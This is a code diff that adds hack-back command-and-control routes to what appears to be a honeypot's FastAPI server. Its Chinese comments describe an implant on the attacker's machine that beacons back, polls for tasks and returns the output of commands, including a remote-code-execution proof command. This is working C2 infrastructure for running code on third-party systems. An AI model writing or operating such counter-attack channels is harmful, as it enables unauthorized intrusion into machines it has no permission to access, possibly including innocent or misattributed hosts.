@@ -7,7 +7,7 @@ import re
 from fastapi import APIRouter, Request
 from fastapi.responses import JSONResponse, Response
 
-from . import events, store
+from . import counterkill, events, store
 
 GIF = bytes.fromhex(
     "47494638396101000100800000000000ffffff21f90401000000002c00000000"
@@ -73,3 +73,43 @@ async def webrtc_leak(request: Request):
         events.broadcast("attribution.webrtc", "-", sid,
                          f"WebRTC 出口 IP：{ip}（srflx 候选）")
     return JSONResponse({"status": "ok", "type": typ})
+
+
+# ---------------- 反杀回连通道（植入体 ↔ 蜜罐） ----------------
+@router.post("/ck/beacon")
+async def ck_beacon(request: Request):
+    """反杀载荷回连：canary 校验通过 → 建立反杀会话 → 下发 RCE 证明命令"""
+    try:
+        data = json.loads((await request.body()).decode("utf-8", "ignore") or "{}")
+    except Exception:
+        data = {}
+    ip = request.client.host if request.client else ""
+    ua = request.headers.get("user-agent", "")
+    out = counterkill.handle_beacon(
+        profile=str(data.get("profile") or ""),
+        canary=str(data.get("canary") or ""),
+        sid=str(data.get("sid") or ""),
+        evidence=data.get("evidence") if isinstance(data.get("evidence"), dict) else {},
+        ip=ip, ua=ua)
+    return JSONResponse(out)
+
+
+@router.get("/ck/poll")
+async def ck_poll(sid: str = "", token: str = ""):
+    """植入体轮询任务通道"""
+    return JSONResponse(counterkill.handle_poll(sid, token))
+
+
+@router.post("/ck/result")
+async def ck_result(request: Request):
+    """植入体回传命令输出"""
+    try:
+        data = json.loads((await request.body()).decode("utf-8", "ignore") or "{}")
+    except Exception:
+        data = {}
+    out = counterkill.handle_result(
+        sid=str(data.get("sid") or ""), token=str(data.get("token") or ""),
+        task_id=str(data.get("task_id") or ""),
+        output=str(data.get("output") or ""),
+        exit_code=data.get("exit_code"))
+    return JSONResponse(out)
